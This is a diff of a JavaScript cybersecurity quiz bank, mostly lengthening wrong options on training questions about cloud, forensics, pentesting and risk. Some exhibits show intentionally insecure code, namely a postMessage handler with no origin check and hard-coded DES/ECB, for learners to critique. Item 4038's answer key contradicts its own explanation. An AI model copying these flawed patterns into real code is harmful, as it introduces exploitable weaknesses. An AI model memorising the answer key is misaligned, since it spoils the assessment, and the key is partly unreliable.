     id: 2907, rank: 3, role: "cloud-security", topic: "Cloud Security", difficulty: "EXPERT",
     q: "Managers want to remove unsanctioned cloud use by telling staff not to discuss it. What is the better approach?",
-    options: ["Ban discussion of cloud tools and discipline anyone who mentions them","Block all cloud services permanently at the network edge","Ignore it, since staff will stop once they are told not to","Offer a fast approved route and use discovery tools to find unsanctioned use"],
+    options: ["Ban discussion of cloud tools and discipline anyone who mentions them in meetings","Block all cloud services permanently at the network edge","Ignore it, since staff will stop once they are told not to","Offer a fast approved route and use discovery tools to find unsanctioned use"],
     correct: 3, why: "Banning discussion drives shadow IT underground. Offer a fast approved route and use discovery tools to find unsanctioned use.",
     hint: "Remove the reason people go around policy."
   },
@@ -21243,7 +21246,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2921, rank: 4, role: "cloud-security", topic: "Threat Detection", difficulty: "EXPERT",
     q: "A team wants both prevention and detection of risky configurations. How do the two guardrail types differ?",
-    options: ["They are the same, since both stop risky changes before deployment","Preventive guardrails only alert, while detective ones roll changes back","Detective guardrails block actions, while preventive ones only log them","Preventive guardrails block risky actions; detective ones alert after the fact"],
+    options: ["They are the same, since both stop risky changes before deployment","Preventive guardrails only alert, while detective ones roll the risky changes back","Detective guardrails block actions, while preventive ones only log them","Preventive guardrails block risky actions; detective ones alert after the fact"],
     correct: 3, why: "Preventive guardrails block risky actions; detective guardrails alert after the fact.",
     hint: "Block versus alert."
   },
@@ -21293,7 +21296,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2928, rank: 4, role: "cloud-security", topic: "Cloud Governance Leadership", difficulty: "EXPERT",
     q: "Cloud apps outside IT control hold company data. What gives discovery and policy?",
-    options: ["A larger perimeter firewall with more rules for cloud traffic","A cloud access security broker integrated with identity and DLP","A separate guest Wi-Fi network for personal cloud use","A ban on USB devices to stop data leaving the company"],
+    options: ["A larger perimeter firewall with more rules for all cloud traffic","A cloud access security broker integrated with identity and DLP","A separate guest Wi-Fi network for personal cloud use","A ban on USB devices to stop data leaving the company"],
     correct: 1, why: "A cloud access security broker integrated with identity and DLP gives discovery and policy over unmanaged cloud apps.",
     hint: "Broker."
   },
@@ -21436,7 +21439,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "A Windows disk image is analysed. Which file system keeps journals, permissions and alternate streams?",
     options: ["FAT32","NTFS","exFAT","ISO 9660"],
     correct: 1, why: "NTFS is the Windows default file system and supports journaling, permissions and alternate data streams.",
-    hint: "NTFS."
+    hint: "It is the default file system on modern Windows."
   },
   {
     id: 2949, rank: 1, role: "digital-forensics", type: "true-false", topic: "Digital Forensics", difficulty: "INTERMEDIATE",
@@ -21696,7 +21699,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2985, rank: 3, role: "digital-forensics", topic: "Digital Forensics", difficulty: "EXPERT",
     q: "An examiner settles on a theory on day one and stops looking. What is the problem?",
-    options: ["Good practice, since early theories make examinations efficient","Required practice, since examiners must state a theory on day one","Efficient practice, since further searching wastes lab time","Confirmation bias, because alternative explanations were not tested"],
+    options: ["Good practice, since early theories make examinations efficient","Required practice, since examiners must state a final theory on day one","Efficient practice, since further searching wastes lab time","Confirmation bias, because alternative explanations were not tested"],
     correct: 3, why: "Settling on a theory on day one and stopping is confirmation bias because alternative explanations were not tested.",
     hint: "Test alternatives."
   },
@@ -24878,7 +24881,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "Which TWO qualities should examination notes have?",
     options: ["Kept only in memory","Accurate","Written at the time of work","Edited to look cleaner","Written months later"],
     correct: [1,2], why: "Notes should be accurate and written at the time of the work.",
-    hint: "Accurate."
+    hint: "Notes must be trustworthy and made close to when the work happened."
   },
   {
     id: 3436, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "File Metadata", difficulty: "BEGINNER",
@@ -25370,14 +25373,14 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3505, rank: 0, role: "generalist", topic: "Endpoint and Malware", difficulty: "BEGINNER",
     q: "Your phone battery is low in an airport. Which option carries the greatest risk?",
-    options: ["Plugging into a free public USB charging port you did not bring yourself","Turning the phone off and charging it from your own mains adapter","Using your own charger and cable in a mains wall socket at the gate","Using a battery pack that you own and have used on previous trips"],
+    options: ["Plugging into a free public USB charging port you did not bring yourself","Turning the phone off and charging it from your own mains adapter","Using your own charger and cable in a mains wall socket at the departure gate","Using a battery pack that you own and have used on previous trips"],
     correct: 0, why: "Public USB ports can be tampered with to move data.",
     hint: "Unknown port."
   },
   {
     id: 3506, rank: 0, role: "generalist", topic: "Antivirus Overconfidence", difficulty: "BEGINNER",
     q: "A user says, 'I have antivirus, so I can open any attachment.' What is wrong with this belief?",
-    options: ["Antivirus cannot scan email at all, so it adds no protection to attachments","Antivirus works only on files that have been saved to a removable USB drive","Antivirus misses some new threats, so unexpected attachments still need caution","Antivirus blocks attachments automatically but only when they are PDF files"],
+    options: ["Antivirus cannot scan email at all, so it adds no protection to any kind of attachment","Antivirus works only on files that have been saved to a removable USB drive","Antivirus misses some new threats, so unexpected attachments still need caution","Antivirus blocks attachments automatically but only when they are PDF files"],
     correct: 2, why: "No tool catches everything; behaviour still matters.",
     hint: "Not perfect."
   },
@@ -25482,7 +25485,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3521, rank: 1, role: "generalist", topic: "Patch Priority Nuance", difficulty: "INTERMEDIATE",
     q: "Two flaws exist. A critical flaw sits on an isolated lab PC. A high flaw sits on an internet-facing server that is being exploited. Which is fixed first?",
-    options: ["The lab PC flaw, because a critical rating outranks high in every case","Whichever flaw was reported first, since order of discovery decides priority","Neither, until the next monthly patch cycle is scheduled","The internet-facing server flaw, because it is exposed and actively exploited"],
+    options: ["The lab PC flaw, because a critical rating outranks high in every case","Whichever flaw was reported first, since order of discovery decides the priority","Neither, until the next monthly patch cycle is scheduled","The internet-facing server flaw, because it is exposed and actively exploited"],
     correct: 3, why: "Exposure and exploitation raise priority above the raw score.",
     hint: "Context."
   },
@@ -25496,7 +25499,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3523, rank: 1, role: "generalist", topic: "Log Tampering Concern", difficulty: "INTERMEDIATE",
     q: "Which log storage design best protects evidence from an attacker who gains admin rights on a server?",
-    options: ["Keep logs on the server but compress them every night","Forward logs in near real time to a separate system the server's admins cannot edit","Email a copy of the logs to the server administrator once a week","Keep logs on the server and make the folder read-only for administrators"],
+    options: ["Keep logs on the server but compress them every night","Forward logs in near real time to a separate system the server's admins cannot edit","Email a copy of the logs to the server administrator once a week","Keep logs on the server and make the folder read-only for administrators and service accounts"],
     correct: 1, why: "Off-box logging resists tampering by a local admin.",
     hint: "Keep logs out of the attacker's reach."
   },
@@ -25647,7 +25650,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3544, rank: 2, role: "generalist", topic: "Code Review", difficulty: "ADVANCED",
     exhibit: "window.addEventListener('message', (event) => {\n  const cmd = JSON.parse(event.data);\n  if (cmd.action === 'setToken') localStorage.setItem('token', cmd.value);\n});",
     q: "A web app accepts messages from an embedded widget with this listener. What is missing?",
-    options: ["A try/catch around JSON.parse, which is the only security issue in the code","Any check of event.origin, so any site that frames or opens the app can send it commands","A call to preventDefault, without which the browser shows the message to the user","A loop over all messages, because the listener handles only the first one it receives"],
+    options: ["A try/catch around JSON.parse, which is the only security issue in the code","Any check of event.origin, so any site that frames or opens the app can send it commands","A call to preventDefault, without which the browser shows the message to the user","A loop over all messages, because the listener handles only the first one it receives each time"],
     correct: 1, why: "postMessage handlers must verify event.origin against an expected value before acting, or any window can drive them.",
     hint: "Who is allowed to send the message?"
   },
@@ -26103,7 +26106,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3608, rank: 2, role: "soc", topic: "Cloud Key Exposure (Tricky)", difficulty: "ADVANCED",
     q: "A cloud access key appears in a public code repository. What is the best first action?",
-    options: ["Delete the commit from the repository and assume the key is safe","Change the key's name in the repository and leave it active","Revoke or rotate the key immediately, then review its activity logs","Wait to see whether anyone actually uses the exposed key"],
+    options: ["Delete the commit from the repository and assume the key is safe from then on","Change the key's name in the repository and leave it active","Revoke or rotate the key immediately, then review its activity logs","Wait to see whether anyone actually uses the exposed key"],
     correct: 2, why: "A leaked cloud key must be revoked or rotated immediately and its activity reviewed. Deleting the commit does not remove the key from copies or history.",
     hint: "Revoke."
   },
@@ -26124,7 +26127,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3611, rank: 2, role: "soc", topic: "Evidence Before Reboot (Tricky)", difficulty: "ADVANCED",
     q: "A suspected compromised server may hold the attacker's tools in memory. What is best?",
-    options: ["Capture memory if justified before any reboot, and document the steps","Reboot first to clear the infection from the server","Disconnect the power and discard the server immediately","Reinstall the operating system before collecting any evidence"],
+    options: ["Capture memory if justified before any reboot, and document the steps","Reboot first to clear the infection from the server","Disconnect the power and discard the server immediately","Reinstall the operating system before collecting any evidence from the server"],
     correct: 0, why: "Memory may hold attacker tools, so capture it before any reboot and document the steps.",
     hint: "Memory first."
   },
@@ -26440,21 +26443,21 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3655, rank: 0, role: "pentest", topic: "Report Audience Choice", difficulty: "BEGINNER",
     q: "Which report section is aimed primarily at executives?",
-    options: ["The executive summary describing business impact in plain language","The appendix containing raw tool output from the scans","The list of command-line options used during the testing","The technical evidence screenshots for each finding"],
+    options: ["The executive summary describing business impact in plain language","The appendix containing raw tool output from the scans","The list of command-line options used during the testing of each system","The technical evidence screenshots for each finding"],
     correct: 0, why: "Different readers need different detail.",
     hint: "Who reads the first page?"
   },
   {
     id: 3656, rank: 0, role: "pentest", topic: "Severity Reasoning", difficulty: "BEGINNER",
     q: "Two findings have the same technical weakness. One is on an internet-facing payment system, one on an isolated test box. How should severity differ?",
-    options: ["Both must have identical ratings because the weakness is the same","The test box rates higher since it is easier to reach","Severity depends only on which tool found the weakness","The payment system finding should rate higher because of exposure and impact"],
+    options: ["Both must have identical ratings because the weakness is the same on each system","The test box rates higher since it is easier to reach","Severity depends only on which tool found the weakness","The payment system finding should rate higher because of exposure and impact"],
     correct: 3, why: "The same weakness is more severe on an internet-facing payment system than on an isolated test box, so severity depends on exposure and impact.",
     hint: "Exposure."
   },
   {
     id: 3657, rank: 0, role: "pentest", topic: "Out of Hours Testing", difficulty: "BEGINNER",
     q: "The rules of engagement allow testing only from 22:00 to 06:00. The tester finds an interesting issue at 07:00. What should they do?",
-    options: ["Continue because the issue looks time sensitive and important","Continue quietly because nobody is watching at that hour","Finish the test and amend the permitted window afterwards","Stop and wait for the next permitted window or ask for approval"],
+    options: ["Continue because the issue looks time sensitive and important to the client","Continue quietly because nobody is watching at that hour","Finish the test and amend the permitted window afterwards","Stop and wait for the next permitted window or ask for approval"],
     correct: 3, why: "Testing outside the agreed window breaks the rules of engagement, so the tester should stop at 06:00 and seek approval to continue.",
     hint: "Stay in the window."
   },
@@ -26532,7 +26535,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3668, rank: 1, role: "pentest", topic: "Risk Table Reading", difficulty: "INTERMEDIATE",
     exhibit: "ID | Exposure | Impact\nF1 | Internet | High\nF2 | Internal | Low\nF3 | Lab | Low\nF4 | Internet | High\nF5 | n/a | Info",
     q: "Using this table, which two findings should be prioritised first?",
-    options: ["F1 and F4, because they are internet-facing with high impact","F3 and F5, because they are the oldest items listed","F2 and F3, because they are the easiest to fix quickly","F2 and F5, because they carry only informational impact"],
+    options: ["F1 and F4, because they are internet-facing with high impact","F3 and F5, because they are the oldest items listed","F2 and F3, because they are the easiest to fix quickly","F2 and F5, because they carry only informational or low impact"],
     correct: 0, why: "F1 and F4 are internet-facing with high impact, so they come first.",
     hint: "Internet-facing."
   },
@@ -26616,7 +26619,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3680, rank: 2, role: "pentest", topic: "Production Safety", difficulty: "ADVANCED",
     q: "Testing a production service during business hours is agreed. Which safeguard is most important?",
-    options: ["Agreed stop conditions and non-disruptive methods with monitoring","No contact plan, so the test stays as realistic as possible","Maximum load tests to prove how resilient the service is","Testing at peak trading time for the most realistic result"],
+    options: ["Agreed stop conditions and non-disruptive methods with monitoring","No contact plan, so the test stays as realistic as possible for the defenders","Maximum load tests to prove how resilient the service is","Testing at peak trading time for the most realistic result"],
     correct: 0, why: "Testing production in business hours needs agreed stop conditions and non-disruptive methods with monitoring.",
     hint: "Avoid harm, and know when to stop."
   },
@@ -26817,7 +26820,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3708, rank: 4, role: "pentest", topic: "Threat-Led Test Phases", difficulty: "EXPERT",
     q: "In a threat-led test of a regulated firm, what normally happens before the red team starts?",
-    options: ["The firm publishes the scenarios to customers","A threat intelligence phase produces targeted scenarios","All security staff are told the exact test dates","The firm fixes every known vulnerability first"],
+    options: ["The firm publishes the scenarios to customers","A threat intelligence phase produces targeted scenarios","All security staff are told the exact test dates in advance","The firm fixes every known vulnerability first"],
     correct: 1, why: "Threat-led frameworks begin with intelligence on relevant actors, which shapes the scenarios the red team then executes under control-group oversight.",
     hint: "What shapes the scenarios?"
   },
@@ -26917,7 +26920,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3722, rank: 0, role: "grc", topic: "Inherent Versus Residual", difficulty: "BEGINNER",
     q: "Which statement correctly describes residual risk?",
-    options: ["The risk remaining after existing controls have been applied","The risk that exists before any controls have been applied","The risk of a regulatory fine and nothing else","The risk that has been transferred to an insurer"],
+    options: ["The risk remaining after existing controls have been applied","The risk that exists before any controls have been applied to it","The risk of a regulatory fine and nothing else","The risk that has been transferred to an insurer"],
     correct: 0, why: "Inherent is before controls; residual is after.",
     hint: "After controls."
   },
@@ -27008,7 +27011,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3735, rank: 1, role: "grc", topic: "Risk Treatment Selection", difficulty: "INTERMEDIATE",
     q: "A company stops offering an online service because the risk is too high. Which risk response is this?",
-    options: ["Transfer, because an insurer now carries some of the loss","Acceptance, because the remaining risk was tolerated","Mitigation, because extra controls were added to the service","Avoidance, because the activity creating the risk has been removed"],
+    options: ["Transfer, because an insurer now carries some of the loss","Acceptance, because the remaining risk was tolerated","Mitigation, because extra controls were added to the service before launch","Avoidance, because the activity creating the risk has been removed"],
     correct: 3, why: "Stopping the service because the risk is too high is risk avoidance, not transfer, acceptance or mitigation.",
     hint: "Stop doing it."
   },
@@ -27022,7 +27025,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3737, rank: 1, role: "grc", topic: "Identity and Access", difficulty: "INTERMEDIATE",
     q: "A cloud provider stores customer data and processes it only on the customer's instructions. What is the provider's role?",
-    options: ["A supervisory authority supervising the controller","The controller, because it physically holds the data","A data subject whose information is being stored","A processor acting on the controller's documented instructions"],
+    options: ["A supervisory authority supervising the controller","The controller, because it physically holds and stores the data","A data subject whose information is being stored","A processor acting on the controller's documented instructions"],
     correct: 3, why: "A provider that processes data only on the customer's instructions is a processor, and the customer is the controller.",
     hint: "Instructions."
   },
@@ -27107,7 +27110,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3749, rank: 2, role: "grc", topic: "ALE Calculation", difficulty: "ADVANCED",
     q: "An asset worth 200,000 has an exposure factor of 25% and an annual rate of occurrence of 0.4. What is the ALE?",
-    options: ["10,000, because ALE equals SLE divided by ARO","80,000, because ALE equals asset value multiplied by ARO","20,000, because SLE is 50,000 and ALE is SLE multiplied by ARO","50,000, because ALE simply equals the single loss expectancy"],
+    options: ["10,000, because ALE equals SLE divided by ARO","80,000, because ALE equals asset value multiplied by ARO","20,000, because SLE is 50,000 and ALE is SLE multiplied by ARO","50,000, because ALE simply equals the single loss expectancy each year"],
     correct: 2, why: "SLE = 200,000 x 0.25 = 50,000; ALE = 50,000 x 0.4.",
     hint: "Multiply."
   },
@@ -27407,7 +27410,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3791, rank: 0, role: "security-engineering", topic: "Encoding Is Not Encryption", difficulty: "BEGINNER",
     q: "A developer 'protects' a secret by Base64-encoding it in a config file. What is the accurate assessment?",
-    options: ["Base64 is reversible encoding with no key, so it gives no real protection","Base64 is safe provided the file name is kept obscure","Base64 is a salted hash that cannot be reversed by anyone","Base64 is strong symmetric encryption and keeps the secret safe"],
+    options: ["Base64 is reversible encoding with no key, so it gives no real protection","Base64 is safe provided the file name is kept obscure","Base64 is a salted hash that cannot be reversed by anyone","Base64 is strong symmetric encryption and keeps the secret safe from attackers"],
     correct: 0, why: "Base64 is reversible encoding with no key, so it hides nothing from anyone who can read the file.",
     hint: "Encoding is not encryption."
   },
@@ -27809,7 +27812,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3847, rank: 4, role: "security-engineering", topic: "Crypto Design Review", difficulty: "EXPERT",
     exhibit: "CODE: Cipher.getInstance(\"DES/ECB/PKCS5Padding\") in 41 files",
     q: "A crypto design is shown. Which design feature best supports cryptographic agility?",
-    options: ["Disabling library updates so the algorithm cannot change unexpectedly","Hard-coding one strong algorithm so developers cannot misconfigure it","Algorithms selected through configuration with versioned formats, not hard-coded","Designing a custom algorithm so that attackers cannot study it"],
+    options: ["Disabling library updates so the algorithm cannot change unexpectedly in production","Hard-coding one strong algorithm so developers cannot misconfigure it","Algorithms selected through configuration with versioned formats, not hard-coded","Designing a custom algorithm so that attackers cannot study it"],
     correct: 2, why: "DES in ECB mode is hard-coded in 41 files. Selecting algorithms through configuration with versioned formats lets them be replaced without code changes.",
     hint: "Configurable."
   },
@@ -27927,14 +27930,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3863, rank: 0, role: "cloud-security", topic: "Public Bucket Reading", difficulty: "BEGINNER",
     exhibit: "Bucket: hr-exports\nBlock public access: Off\nObject ACL: public-read\nRegion: eu-west-1",
     q: "Which pair of settings in this bucket description creates the most exposure?",
-    options: ["The tag values attached to the bucket by the owner","Public access block off and objects readable by anyone","The creation date and the total size of the bucket","The bucket name and the region in which it was created"],
+    options: ["The tag values attached to the bucket by the owner","Public access block off and objects readable by anyone","The creation date and the total size of the bucket","The bucket name and the region in which it was first created"],
     correct: 1, why: "Public access block off and objects readable by anyone together expose the bucket's contents.",
     hint: "Public."
   },
   {
     id: 3864, rank: 0, role: "cloud-security", topic: "SaaS Customer Duty", difficulty: "BEGINNER",
     q: "In SaaS, which task usually remains the customer's responsibility?",
-    options: ["Managing user access and configuring the application securely","Patching the provider's servers each month","Replacing failed hardware in the provider's racks","Maintaining the data centre where the service runs"],
+    options: ["Managing user access and configuring the application securely","Patching the provider's servers each month","Replacing failed hardware in the provider's racks","Maintaining the data centre where the service runs and its power supply"],
     correct: 0, why: "In SaaS the customer remains responsible for managing user access and configuring the application securely.",
     hint: "Your users."
   },
@@ -28139,7 +28142,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3893, rank: 2, role: "cloud-security", topic: "Private Endpoint Benefit", difficulty: "ADVANCED",
     q: "What is a main benefit of private endpoints?",
-    options: ["Traffic to the service avoids the public internet","They encrypt the service's disks","They remove the need for identity management","They stop all logging"],
+    options: ["Traffic to the service avoids the public internet","They encrypt the service's disks","They remove the need for identity management on the service","They stop all logging"],
     correct: 0, why: "Private endpoints keep traffic to the service off the public internet, reducing exposure.",
     hint: "Private path."
   },
@@ -28413,7 +28416,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3931, rank: 0, role: "digital-forensics", topic: "Matching Hashes Meaning", difficulty: "BEGINNER",
     exhibit: "Source SHA-256: 9f2c...a41e\nImage SHA-256: 9f2c...a41e",
     q: "The hash of a forensic image matches the hash of the source drive. What does this establish?",
-    options: ["The owner of the drive has been identified","The drive contains no malware of any kind","The image is an exact copy of the source at the time of imaging","The drive was never tampered with before it was seized"],
+    options: ["The owner of the drive has been identified","The drive contains no malware of any kind","The image is an exact copy of the source at the time of imaging","The drive was never tampered with before it was seized by the officers"],
     correct: 2, why: "Matching hashes show identical content, not innocence or origin.",
     hint: "Identical copy."
   },
@@ -28449,7 +28452,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3936, rank: 0, role: "digital-forensics", topic: "Custody Record Content", difficulty: "BEGINNER",
     q: "Which detail belongs in a chain of custody form?",
-    options: ["The cost of running the case to date","Who handled the item, when, and for what purpose","The room temperature where the item was stored","The suspect's favourite music and hobbies"],
+    options: ["The cost of running the case to date","Who handled the item, when, and for what purpose","The room temperature where the item was stored overnight","The suspect's favourite music and hobbies"],
     correct: 1, why: "A chain of custody form records who handled the item, when and for what purpose.",
     hint: "Who and when."
   },
@@ -28554,7 +28557,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3951, rank: 1, role: "digital-forensics", topic: "Packet Capture Use", difficulty: "INTERMEDIATE",
     q: "What can packet capture help reconstruct?",
-    options: ["The user's passwords at rest on the device","Network conversations and suspicious destinations","Screen contents displayed to the user","Deleted emails stored on a local disk"],
+    options: ["The user's passwords at rest on the device's hard drive","Network conversations and suspicious destinations","Screen contents displayed to the user","Deleted emails stored on a local disk"],
     correct: 1, why: "A packet capture helps reconstruct network conversations and suspicious destinations.",
     hint: "Packets."
   },
@@ -28617,7 +28620,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 3960, rank: 2, role: "digital-forensics", topic: "Mount Safely", difficulty: "ADVANCED",
     q: "What is the safest way to mount an evidence image for analysis?",
-    options: ["As a network share anyone can open","Without hash verification to save time","Read-write so notes can be added","Read-only, verifying hashes before and after"],
+    options: ["As a network share anyone can open","Without hash verification to save time on large cases","Read-write so notes can be added","Read-only, verifying hashes before and after"],
     correct: 3, why: "Mount an evidence image read-only and verify hashes before and after to preserve integrity.",
     hint: "Read-only."
   },
@@ -28991,7 +28994,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4011, rank: 0, role: "generalist", topic: "Red Flag: Security Fundamentals", difficulty: "BEGINNER",
     exhibit: "Badge log 08:57: door=MainEntrance user=staff-412 result=GRANTED\nHelp desk ticket: Caller asks to reset CEO password now, cannot verify, says it is urgent\nFirewall change CR-9012: open port 443 to web server, approved and tested\nPatch report: 97% of laptops compliant, 3% pending reboot",
     q: "Tabletop exercise for the claims team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A documented, approved change to open a web port","A staff badge opening the main entrance in the morning","A caller pushing for an unverified urgent password reset","Patch compliance at 97% with a few reboots pending"],
+    options: ["A documented, approved change to open a web port","A staff badge opening the main entrance in the morning rush","A caller pushing for an unverified urgent password reset","Patch compliance at 97% with a few reboots pending"],
     correct: 2, why: "Pressure plus no verification suggests social engineering. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -29021,7 +29024,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4015, rank: 0, role: "generalist", topic: "Root Cause: Security Fundamentals", difficulty: "BEGINNER",
     exhibit: "2025-03-01 02:14 FAIL user=asmith src=203.0.113.50\n2025-03-01 02:14 FAIL user=bjones src=203.0.113.50\n2025-03-01 02:15 FAIL user=cwu src=203.0.113.50",
     q: "Several staff are locked out of their accounts every Monday morning, and sign-in logs show many failed attempts from one external address over the weekend. What is the most likely root cause?",
-    options: ["A recent software update corrupted the stored password hashes","Staff forget their passwords over the weekend and retry repeatedly on Monday","An automated password-guessing attack is triggering the account lockout policy","The directory server clock drifts and rejects valid sign-ins"],
+    options: ["A recent software update corrupted the stored password hashes","Staff forget their passwords over the weekend and retry repeatedly on Monday mornings","An automated password-guessing attack is triggering the account lockout policy","The directory server clock drifts and rejects valid sign-ins"],
     correct: 2, why: "Many weekend failures from one source point to automation.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -29035,7 +29038,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4017, rank: 0, role: "generalist", topic: "Remediation: Security Fundamentals", difficulty: "BEGINNER",
     q: "Problem: Staff share client contracts through a personal file sharing account. Which remediation is best?",
-    options: ["Offer a quick approved alternative and explain why personal accounts are risky","Move all contracts to paper only","Fine staff each time a contract is shared externally without a policy review","Block the entire internet during working hours"],
+    options: ["Offer a quick approved alternative and explain why personal accounts are risky","Move all contracts to paper only","Fine staff each time a contract is shared externally without a policy review meeting","Block the entire internet during working hours"],
     correct: 0, why: "Staff use a personal sharing account because it is easy. Offering a quick approved alternative and explaining the risk fixes the cause better than fines or paper.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -29043,7 +29046,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4018, rank: 0, role: "generalist", topic: "Remediation: Security Fundamentals", difficulty: "BEGINNER",
     exhibit: "2025-03-01 02:14 FAIL user=asmith src=203.0.113.50\n2025-03-01 02:14 FAIL user=bjones src=203.0.113.50\n2025-03-01 02:15 FAIL user=cwu src=203.0.113.50",
     q: "Problem: Weekend failed sign-ins from one external address lock staff out each Monday. Which remediation is best?",
-    options: ["Force every employee to change their password to a longer one only","Disable the lockout policy so staff are never locked out","Reboot the directory server each Sunday night","Enable alerting on bursts of failed sign-ins and review lockout settings"],
+    options: ["Force every employee to change their password to a longer one only, with no other change","Disable the lockout policy so staff are never locked out","Reboot the directory server each Sunday night","Enable alerting on bursts of failed sign-ins and review lockout settings"],
     correct: 3, why: "The weekend failures are an automated guessing attack. Alerting on bursts lets the team respond quickly, and reviewing lockout settings (thresholds, smart lockout) stops the attack locking real staff out.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -29194,7 +29197,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4038, rank: 1, role: "generalist", topic: "Remediation: Security Fundamentals", difficulty: "INTERMEDIATE",
     exhibit: "Server: shop.example.com\nSoftware: ExampleCMS 4.2.1 (fixed in 4.2.9)\nFinding: CVE-2024-0001 Critical\nFirst published: 6 months ago",
     q: "Problem: A public web server runs software with a known critical flaw that has a patch. Which remediation is best?",
-    options: ["Restrict exposure of the server with a WAF or network rule while patching","Disable the scanner that found the flaw","Remove the version banner so scanners can no longer detect the software","Wait until the next annual maintenance window"],
+    options: ["Restrict exposure of the server with a WAF or network rule while patching","Disable the scanner that found the flaw","Remove the version banner so scanners can no longer detect the software and its version","Wait until the next annual maintenance window"],
     correct: 0, why: "A patch (4.2.9) has been available for six months for a critical flaw on a public server, so apply it now, with testing.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -29231,7 +29234,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4043, rank: 1, role: "generalist", topic: "Root Cause: Security Fundamentals", difficulty: "INTERMEDIATE",
     q: "During a ransomware drill the team found its nightly backups could not be restored because the backup job had silently failed for weeks. What is the most likely root cause?",
-    options: ["Nightly schedules are unsuitable for any backup strategy","Backups were never tested or monitored, so failures went unnoticed","The restore tool is too old to read any backup","Ransomware always deletes backups regardless of location"],
+    options: ["Nightly schedules are unsuitable for any kind of backup strategy at all","Backups were never tested or monitored, so failures went unnoticed","The restore tool is too old to read any backup","Ransomware always deletes backups regardless of location"],
     correct: 1, why: "Backups had silently failed for weeks and were never tested, so restore tests and job-failure alerting are the root cause.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -29246,7 +29249,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4045, rank: 1, role: "generalist", topic: "Red Flag: Security Fundamentals", difficulty: "INTERMEDIATE",
     exhibit: "Training log: 94% of staff completed phishing module this quarter\nHelp desk ticket: User forgot password, identity verified by manager callback\nFrom: hr@company.com  Subject: Open enrolment starts Monday (link on intranet)\nBackup report: Job FileServer FAILED x14 consecutive nights; ticket status Closed - no action",
     q: "Maintenance window for the treasury team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A password reset after a manager call-back","High training completion this quarter","A routine HR notice pointing to the intranet","Fourteen failed backups with the ticket closed"],
+    options: ["A password reset after a manager call-back","High training completion this quarter","A routine HR notice pointing to the intranet page","Fourteen failed backups with the ticket closed"],
     correct: 3, why: "Repeated failures closed without action leave no recovery. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -29315,7 +29318,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4054, rank: 1, role: "generalist", topic: "Red Flag: Security Fundamentals", difficulty: "INTERMEDIATE",
     exhibit: "DNS query log: 1,900 TXT queries to a1b2c3.tunnel-update.biz in one hour from a laptop\nVendor access: acme-support VPN 35 minutes, ticket INC-2231, 12 MB transferred\nHelp desk ticket: User forgot password, identity verified by manager callback\nTraining log: 94% of staff completed phishing module this quarter",
     q: "Post-incident review for the marketing team. Which entry in the exhibit is the strongest red flag?",
-    options: ["High training completion this quarter","Many TXT queries to a random-looking domain","A password reset after a manager call-back","A short vendor session tied to a ticket"],
+    options: ["High training completion this quarter","Many TXT queries to a random-looking domain","A password reset after a manager call-back check","A short vendor session tied to a ticket"],
     correct: 1, why: "This pattern is consistent with DNS tunnelling. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -29382,7 +29385,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4063, rank: 2, role: "generalist", topic: "Root Cause: Security Fundamentals", difficulty: "ADVANCED",
     q: "Analysts ignored a genuine alert last week because the dashboard shows 3,000 alerts a day, most of them informational. What is the most likely root cause?",
-    options: ["The SIEM tool is broken whenever more than 100 alerts appear","Analysts are not capable of reading dashboards","The dashboard hides alerts that are important by default","Alert rules were never tuned, so low-value alerts bury high-value ones"],
+    options: ["The SIEM tool is broken whenever more than 100 alerts appear in a single day","Analysts are not capable of reading dashboards","The dashboard hides alerts that are important by default","Alert rules were never tuned, so low-value alerts bury high-value ones"],
     correct: 3, why: "Untuned detections create noise that hides real events.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -29405,7 +29408,7 @@ window.CYBERQUIZ_QUESTIONS = [
